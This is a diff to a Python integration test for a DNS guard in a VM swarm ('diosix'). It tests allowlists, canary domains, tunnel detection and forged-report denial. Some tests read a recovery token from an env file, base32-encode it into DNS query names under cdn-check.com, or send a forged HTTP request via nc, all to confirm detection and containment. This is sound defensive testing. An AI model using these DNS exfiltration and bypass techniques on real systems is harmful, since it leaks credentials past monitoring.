@@ -19,6 +19,10 @@ sys.dont_write_bytecode = True
 
 REPO = pathlib.Path(__file__).resolve().parents[1]
 sys.path.insert(0, str(REPO / "scripts"))
+from lib.child_console import (  # noqa: E402
+    run_child_console,
+    wait_child_ctrl,
+)
 from lib.swarm_harness import (  # noqa: E402
     ensure_host_ssh_key,
     pick_free_port,
@@ -256,14 +260,20 @@ class VmRunner:
             time.sleep(1)
         raise TimeoutError("Timed out waiting for QEMU SSH")
 
-    def wait_child_ssh(self, vm_name, timeout=120):
-        deadline = time.time() + timeout
-        while time.time() < deadline:
-            r = self.ssh(f"dsx ssh {vm_name} true", timeout=15)
-            if r.returncode == 0:
-                return
-            time.sleep(2)
-        raise TimeoutError(f"Child VM {vm_name} SSH not ready in {timeout}s")
+    def wait_child_ctrl(self, vm_name, timeout=120):
+        wait_child_ctrl(self.ssh, vm_name, timeout=timeout)
+
+    def run_child(self, vm_name, remote_cmd, timeout=60):
+        prefix = ["ssh", *self.ssh_opts, "root@127.0.0.1"]
+        return run_child_console(prefix, vm_name, remote_cmd, timeout=timeout)
+
+    def must_child(self, label, vm_name, remote_cmd, timeout=60):
+        r = self.run_child(vm_name, remote_cmd, timeout=timeout)
+        if r.returncode != 0:
+            raise AssertionError(
+                f"{label} failed (rc={r.returncode}): {r.stdout} {r.stderr}"
+            )
+        return r
 
     def child_map(self):
         st = parse_json_any(
@@ -336,48 +346,49 @@ def scenario1_cluster_allowlist_and_drop(vm, mock_dns, uport):
         "spawn wan-vm",
         "dsx run diosix-node --name wan-vm --ram 128M --net wan --leaf",
     )
-    vm.wait_child_ssh("local-vm", timeout=120)
-    vm.wait_child_ssh("wan-vm", timeout=120)
+    vm.wait_child_ctrl("local-vm", timeout=120)
+    vm.wait_child_ctrl("wan-vm", timeout=120)
     cmap = vm.child_map()
     local_cid = cmap["local-vm"]["cid"]
     wan_cid = cmap["wan-vm"]["cid"]
 
-    rc = vm.must_ssh(
-        "check local-vm resolv.conf", "dsx ssh local-vm 'cat /etc/resolv.conf'"
+    rc = vm.must_child(
+        "check local-vm resolv.conf", "local-vm", "cat /etc/resolv.conf"
     ).stdout
     assert "nameserver 10.0.3.1" in rc, rc
 
     q_udp = parse_json_any(
-        vm.must_ssh(
+        vm.must_child(
             "local-vm UDP diosix-parent",
-            "dsx ssh local-vm 'dsx dns query diosix-parent "
-            "--server 10.0.3.1 --json'",
+            "local-vm",
+            "dsx dns query diosix-parent --server 10.0.3.1 --json",
         ).stdout
     )
     assert q_udp["rcode"] == 0 and q_udp["ip"] == "10.0.3.1", q_udp
 
     q_tcp = parse_json_any(
-        vm.must_ssh(
+        vm.must_child(
             "local-vm TCP diosix-parent",
-            "dsx ssh local-vm 'dsx dns query diosix-parent "
-            "--server 10.0.3.1 --tcp --json'",
+            "local-vm",
+            "dsx dns query diosix-parent --server 10.0.3.1 --tcp --json",
         ).stdout
     )
     assert q_tcp["rcode"] == 0 and q_tcp["ip"] == "10.0.3.1", q_tcp
 
     q_aaaa = parse_json_any(
-        vm.must_ssh(
+        vm.must_child(
             "local-vm AAAA NODATA",
-            "dsx ssh local-vm 'dsx dns query diosix-parent "
-            "--server 10.0.3.1 --type AAAA --json'",
+            "local-vm",
+            "dsx dns query diosix-parent --server 10.0.3.1 --type AAAA --json",
         ).stdout
     )
     assert q_aaaa["rcode"] == 0 and q_aaaa["answers"] == 0, q_aaaa
 
     q_loc_ext = parse_json_any(
-        vm.must_ssh(
+        vm.must_child(
             "local-vm external REFUSED",
-            "dsx ssh local-vm 'dsx dns query dl-cdn.alpinelinux.org --json'",
+            "local-vm",
+            "dsx dns query dl-cdn.alpinelinux.org --json",
         ).stdout
     )
     assert q_loc_ext["rcode"] == 5, q_loc_ext
@@ -396,17 +407,19 @@ def scenario1_cluster_allowlist_and_drop(vm, mock_dns, uport):
     assert al_r["ok"] is True, al_r
 
     q_wan_ok = parse_json_any(
-        vm.must_ssh(
+        vm.must_child(
             "wan-vm allowed resolve",
-            "dsx ssh wan-vm 'dsx dns query dl-cdn.alpinelinux.org --json'",
+            "wan-vm",
+            "dsx dns query dl-cdn.alpinelinux.org --json",
         ).stdout
     )
     assert q_wan_ok["rcode"] == 0 and q_wan_ok["ip"] == ANSWER_IP, q_wan_ok
 
     q_wan_bad = parse_json_any(
-        vm.must_ssh(
+        vm.must_child(
             "wan-vm unallowed REFUSED",
-            "dsx ssh wan-vm 'dsx dns query c2.unallowed.org --json'",
+            "wan-vm",
+            "dsx dns query c2.unallowed.org --json",
         ).stdout
     )
     assert q_wan_bad["rcode"] == 5, q_wan_bad
@@ -415,9 +428,9 @@ def scenario1_cluster_allowlist_and_drop(vm, mock_dns, uport):
     assert vm.child_map()["wan-vm"]["mode"] == "normal"
     assert not mock_dns.seen_substring("c2.unallowed.org")
 
-    bypass = vm.ssh(
-        "dsx ssh wan-vm 'dsx dns query dl-cdn.alpinelinux.org "
-        "--server 10.0.2.3 --json'",
+    bypass = vm.run_child(
+        "wan-vm",
+        "dsx dns query dl-cdn.alpinelinux.org --server 10.0.2.3 --json",
         timeout=20,
     )
     assert bypass.returncode != 0, f"Bypass to 10.0.2.3 passed: {bypass.stdout}"
@@ -425,9 +438,10 @@ def scenario1_cluster_allowlist_and_drop(vm, mock_dns, uport):
 
 
 def scenario2_canary_domains(vm, mock_dns, local_cid):
-    env_txt = vm.must_ssh(
+    env_txt = vm.must_child(
         "read local-vm .parent_recovery.env",
-        "dsx ssh local-vm 'cat /etc/diosix/.parent_recovery.env'",
+        "local-vm",
+        "cat /etc/diosix/.parent_recovery.env",
     ).stdout
     vault_host = parse_env_var(env_txt, "DIOSIX_RECOVERY_VAULT_HOST")
     assert vault_host.endswith(".canary.diosix.internal"), vault_host
@@ -446,10 +460,7 @@ def scenario2_canary_domains(vm, mock_dns, local_cid):
     assert "secrets.corp.internal" in can_list["canaries"], can_list
 
     trig_bg = detached_dns_query(vault_host, "10.0.3.1")
-    vm.must_ssh(
-        "local-vm queries recovery vault canary",
-        f"dsx ssh local-vm {subprocess.list2cmdline([trig_bg])}",
-    )
+    vm.must_child("local-vm queries recovery vault canary", "local-vm", trig_bg)
     ev2, _ = wait_for_event(vm, "dns_canary_hit", local_cid, timeout=20)
     assert ev2["contained"] is True, ev2
     assert ev2["snapshot"].endswith(".snap"), ev2
@@ -461,13 +472,10 @@ def scenario2_canary_domains(vm, mock_dns, local_cid):
         "spawn canary-vm",
         "dsx run diosix-node --name canary-vm --ram 128M --net local --leaf",
     )
-    vm.wait_child_ssh("canary-vm", timeout=120)
+    vm.wait_child_ctrl("canary-vm", timeout=120)
     can_cid = vm.child_map()["canary-vm"]["cid"]
     trig2_bg = detached_dns_query("api.secrets.corp.internal", "10.0.3.1")
-    vm.must_ssh(
-        "canary-vm queries custom canary",
-        f"dsx ssh canary-vm {subprocess.list2cmdline([trig2_bg])}",
-    )
+    vm.must_child("canary-vm queries custom canary", "canary-vm", trig2_bg)
     ev2b, _ = wait_for_event(vm, "dns_canary_hit", can_cid, timeout=20)
     assert ev2b["contained"] is True, ev2b
     assert vm.child_map()["canary-vm"]["mode"] == "jail"
@@ -485,7 +493,7 @@ def scenario3_secret_exfil_in_qname(vm, mock_dns, wan_cid):
         "spawn exfil-llm",
         "dsx run diosix-node --name exfil-llm --ram 128M --net wan --leaf",
     )
-    vm.wait_child_ssh("exfil-llm", timeout=120)
+    vm.wait_child_ctrl("exfil-llm", timeout=120)
     llm_cid = vm.child_map()["exfil-llm"]["cid"]
     vm.must_ssh(
         "allow exfil-llm zone",
@@ -498,18 +506,16 @@ def scenario3_secret_exfil_in_qname(vm, mock_dns, wan_cid):
         .rstrip("=")
     )
     llm_bg = detached_dns_query(f"{llm_b32}.cdn-check.com", "10.0.3.1")
-    vm.must_ssh(
-        "exfil-llm >24B base32 llm.secret query",
-        f"dsx ssh exfil-llm {subprocess.list2cmdline([llm_bg])}",
-    )
+    vm.must_child("exfil-llm >24B base32 llm.secret query", "exfil-llm", llm_bg)
     ev_llm, _ = wait_for_event(vm, "dns_secret_exfil", llm_cid, timeout=20)
     assert ev_llm["contained"] is True, ev_llm
     assert not mock_dns.seen_substring(llm_b32)
     vm.must_ssh("stop exfil-llm", "dsx stop exfil-llm")
 
-    env_txt = vm.must_ssh(
+    env_txt = vm.must_child(
         "read wan-vm .parent_recovery.env",
-        "dsx ssh wan-vm 'cat /etc/diosix/.parent_recovery.env'",
+        "wan-vm",
+        "cat /etc/diosix/.parent_recovery.env",
     ).stdout
     tok = parse_env_var(env_txt, "DIOSIX_PARENT_RECOVERY_TOKEN")
     b32 = base64.b32encode(tok.encode("ascii")).decode("ascii").lower()
@@ -519,10 +525,7 @@ def scenario3_secret_exfil_in_qname(vm, mock_dns, wan_cid):
     exfil_q = f"{p1}.{p2}.cdn-check.com"
 
     trig_bg = detached_dns_query(exfil_q, "10.0.3.1")
-    vm.must_ssh(
-        "wan-vm base32 secret exfil query",
-        f"dsx ssh wan-vm {subprocess.list2cmdline([trig_bg])}",
-    )
+    vm.must_child("wan-vm base32 secret exfil query", "wan-vm", trig_bg)
     ev3, _ = wait_for_event(vm, "dns_secret_exfil", wan_cid, timeout=20)
     assert ev3["contained"] is True, ev3
     assert vm.child_map()["wan-vm"]["mode"] == "jail"
@@ -535,25 +538,23 @@ def scenario4_entropy_tunnel_and_ocsf(vm, mock_dns):
         "spawn tunnel-vm",
         "dsx run diosix-node --name tunnel-vm --ram 128M --net wan --leaf",
     )
-    vm.wait_child_ssh("tunnel-vm", timeout=120)
+    vm.wait_child_ctrl("tunnel-vm", timeout=120)
     tun_cid = vm.child_map()["tunnel-vm"]["cid"]
     vm.must_ssh(
         "allow tunnel-vm zones",
         "dsx dns allow tunnel-vm alpinelinux.org,cdn-check.com --json",
     )
     ok_r = parse_json_any(
-        vm.must_ssh(
+        vm.must_child(
             "tunnel-vm benign resolve",
-            "dsx ssh tunnel-vm 'dsx dns query dl-cdn.alpinelinux.org --json'",
+            "tunnel-vm",
+            "dsx dns query dl-cdn.alpinelinux.org --json",
         ).stdout
     )
     assert ok_r["rcode"] == 0 and ok_r["ip"] == ANSWER_IP, ok_r
 
     trig_bg = detached_dns_query(f"{TUNNEL_SUB}.cdn-check.com", "10.0.3.1")
-    vm.must_ssh(
-        "tunnel-vm high-entropy query",
-        f"dsx ssh tunnel-vm {subprocess.list2cmdline([trig_bg])}",
-    )
+    vm.must_child("tunnel-vm high-entropy query", "tunnel-vm", trig_bg)
     ev4, _ = wait_for_event(vm, "dns_tunneling_detected", tun_cid, timeout=20)
     assert ev4["contained"] is True, ev4
     assert vm.child_map()["tunnel-vm"]["mode"] == "jail"
@@ -589,16 +590,17 @@ def assert_default_dns_tunnel_non_jail(vm, uport):
         "spawn tun-def-vm",
         "dsx run diosix-node --name tun-def-vm --ram 128M --net wan --leaf",
     )
-    vm.wait_child_ssh("tun-def-vm", timeout=120)
+    vm.wait_child_ctrl("tun-def-vm", timeout=120)
     def_cid = vm.child_map()["tun-def-vm"]["cid"]
     vm.must_ssh(
         "allow tun-def-vm zone",
         "dsx dns allow tun-def-vm cdn-check.com --json",
     )
     q1 = detached_dns_query(f"{TUNNEL_SUB}.cdn-check.com", "10.0.3.1")
-    vm.must_ssh(
+    vm.must_child(
         "tun-def-vm 1st high-entropy query (default non-jail)",
-        f"dsx ssh tun-def-vm {subprocess.list2cmdline([q1])}",
+        "tun-def-vm",
+        q1,
     )
     ev_def, _ = wait_for_event(vm, "dns_tunneling_detected", def_cid, timeout=20)
     assert ev_def["contained"] is False, ev_def
@@ -609,10 +611,7 @@ def assert_default_dns_tunnel_non_jail(vm, uport):
         "p7q4r8t5v2w6z9x3c7b4n8j5f2h9k7b2c3",
     ):
         q_bg = detached_dns_query(f"{pfx}.cdn-check.com", "10.0.3.1")
-        vm.must_ssh(
-            "tun-def-vm sustained tunnel hit",
-            f"dsx ssh tun-def-vm {subprocess.list2cmdline([q_bg])}",
-        )
+        vm.must_child("tun-def-vm sustained tunnel hit", "tun-def-vm", q_bg)
         time.sleep(1)
     deadline = time.time() + 15
     while time.time() < deadline:
@@ -638,18 +637,17 @@ def scenario5_router_dns_guard_ceiling(vm):
         "spawn benign-sib",
         "dsx run diosix-node --name benign-sib --ram 128M --net local --leaf",
     )
-    vm.wait_child_ssh("dns-router", timeout=120)
-    vm.wait_child_ssh("chained-dns", timeout=120)
-    vm.wait_child_ssh("benign-sib", timeout=120)
+    vm.wait_child_ctrl("dns-router", timeout=120)
+    vm.wait_child_ctrl("chained-dns", timeout=120)
+    vm.wait_child_ctrl("benign-sib", timeout=120)
 
     vm.must_ssh(
         "chain chained-dns via dns-router",
         "dsx net route chained-dns --via dns-router",
     )
     r_st = parse_json_any(
-        vm.must_ssh(
-            "router dns status",
-            "dsx ssh dns-router 'dsx dns status --json'",
+        vm.must_child(
+            "router dns status", "dns-router", "dsx dns status --json"
         ).stdout
     )
     assert r_st["daemon_running"] is True, r_st
@@ -675,17 +673,17 @@ def scenario5_router_dns_guard_ceiling(vm):
         f"{forged}"
     )
     forge_cmd = b64_nc_http_cmd("diosix-parent", 8080, forge_req)
-    fr = vm.must_ssh(
-        "forged dns-report ceiling attempt",
-        f"dsx ssh dns-router {subprocess.list2cmdline([forge_cmd])}",
+    fr = vm.must_child(
+        "forged dns-report ceiling attempt", "dns-router", forge_cmd
     )
     assert "403" in fr.stdout and "dns_ceiling_denied" in fr.stdout, fr.stdout
     assert vm.child_map()["benign-sib"]["mode"] == "normal"
 
     for extra_flag in ("", " --tcp"):
-        direct_bypass = vm.ssh(
-            "dsx ssh chained-dns 'dsx dns query dl-cdn.alpinelinux.org "
-            f"--server 10.0.3.1{extra_flag} --json'",
+        direct_bypass = vm.run_child(
+            "chained-dns",
+            "dsx dns query dl-cdn.alpinelinux.org "
+            f"--server 10.0.3.1{extra_flag} --json",
             timeout=20,
         )
         assert direct_bypass.returncode != 0, (
@@ -696,10 +694,7 @@ def scenario5_router_dns_guard_ceiling(vm):
     trap_bg = detached_dns_query(
         "parent-vault.diosix.internal", f"10.0.3.{rtr_cid}"
     )
-    vm.must_ssh(
-        "chained-dns hits router DNS canary",
-        f"dsx ssh chained-dns {subprocess.list2cmdline([trap_bg])}",
-    )
+    vm.must_child("chained-dns hits router DNS canary", "chained-dns", trap_bg)
     ev5, final_ev = wait_for_event(vm, "dns_canary_hit", ch_cid, timeout=20)
     assert ev5["source_tier"] == "service_vm", ev5
     assert ev5["contained"] is True, ev5
